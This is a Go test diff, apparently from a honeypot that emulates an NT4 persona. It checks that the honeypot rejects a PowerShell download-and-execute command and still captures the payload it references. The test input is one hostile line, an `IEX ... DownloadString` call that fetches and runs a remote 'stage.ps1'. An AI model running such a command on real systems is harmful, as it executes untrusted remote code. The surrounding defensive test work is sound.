@@ -117,6 +117,39 @@ func TestHarvestInputURLsOnFailedWindowsNT4Command(t *testing.T) {
 	}
 }
 
+func TestHarvestIEXOnPersonaWithoutPowerShell(t *testing.T) {
+	nt4, err := windows11.NewNT40(nil, windows11.Config{})
+	if err != nil {
+		t.Fatalf("NewNT40: %v", err)
+	}
+	const payloadURL = "https://93.184.216.34/stage.ps1"
+	payload := bytes.Repeat([]byte("Write-Output 'captured'\r\n"), 3)
+	fetcher := &fakeURLFetcher{replies: map[string]*fetch.Response{
+		payloadURL: {URL: payloadURL, Code: http.StatusOK, Body: payload},
+	}}
+	var got sample
+	h := New(Config{
+		Env: nt4, Fetcher: fetcher,
+		OnSample: func(p, sourceURL string, _, data []byte) {
+			got = sample{path: p, url: sourceURL, data: string(data)}
+		},
+	})
+
+	res := h.Exec(t.Context(), &ExecRequest{
+		AuthMethod: "http/unrouted-injection",
+		RemoteAddr: "203.0.113.9:1234",
+		Cmd:        `IEX (New-Object Net.WebClient).DownloadString('` + payloadURL + `')`,
+	})
+	h.WaitURLFetches()
+
+	if res.ExitCode == 0 || !strings.Contains(res.Stderr, "not recognized") {
+		t.Errorf("NT4 IEX response exit=%d stdout=%q stderr=%q", res.ExitCode, res.Stdout, res.Stderr)
+	}
+	if got.path != "stage.ps1" || got.url != payloadURL || got.data != string(payload) {
+		t.Errorf("IEX sample = %+v", got)
+	}
+}
+
 func TestHarvestHTTPRequestURLsFilteringAndDedupe(t *testing.T) {
 	ctx := t.Context()
 	nt4, err := windows11.NewNT40(nil, windows11.Config{})
